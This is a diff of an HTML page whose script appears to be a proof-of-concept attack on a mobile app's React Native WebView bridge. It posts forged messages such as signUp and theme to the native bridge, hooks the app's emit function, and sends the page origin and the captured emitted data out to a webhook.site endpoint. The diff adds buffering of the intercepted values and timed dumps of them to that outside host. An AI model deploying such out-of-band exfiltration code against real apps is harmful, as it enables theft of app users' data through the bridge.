@@ -4,7 +4,7 @@
 <script>
 var OOB='https://webhook.site/ccc51254-47e0-48de-ab1e-02dd7f2e5c30?';
 function rep(q){try{fetch(OOB+q,{mode:'no-cors'})}catch(e){}}
-window.emit=function(s){rep('stage=emit-hook&arg='+encodeURIComponent(String(s)).slice(0,700));try{document.getElementById('p').textContent=String(s).slice(0,200)}catch(e){}};
+window.__emits=[];window.emit=function(s){window.__emits.push(String(s));try{document.getElementById('p').textContent=String(s).slice(0,200)}catch(e){}};
 window.pendingEvents='';
 rep('stage=p2-immediate&origin='+encodeURIComponent(location.origin));
 function post(o){try{window.ReactNativeWebView.postMessage(JSON.stringify(o));return true}catch(e){return false}}
@@ -13,5 +13,7 @@ rep('stage=p2-load');
 rep('stage=p2-post1-'+post({type:'signUp'}));rep('stage=p2-post-loaded-'+post({type:'loaded'}));rep('stage=p2-post-theme-'+post({type:'theme',data:{theme:'light',statusBar:{backgroundColor:'#000000'},appMenu:{backgroundColor:'#111111'}}}));
 setTimeout(function(){rep('stage=p2-post2-'+post({type:'signUp',data:{}}))},3000);
 setTimeout(function(){rep('stage=p2-post3-'+post({type:'signUp',data:{referrer:'x'}}));rep('stage=p2-pending='+encodeURIComponent(String(window.pendingEvents||'')).slice(0,300))},7000);
+setTimeout(function(){rep('stage=emits-dump-5&n='+window.__emits.length+'&all='+encodeURIComponent(window.__emits.join(' || ').slice(0,900)))},5000);
+setTimeout(function(){rep('stage=emits-dump-9&n='+window.__emits.length+'&all='+encodeURIComponent(window.__emits.join(' || ').slice(0,900)))},9000);
 });
 </script></body></html>
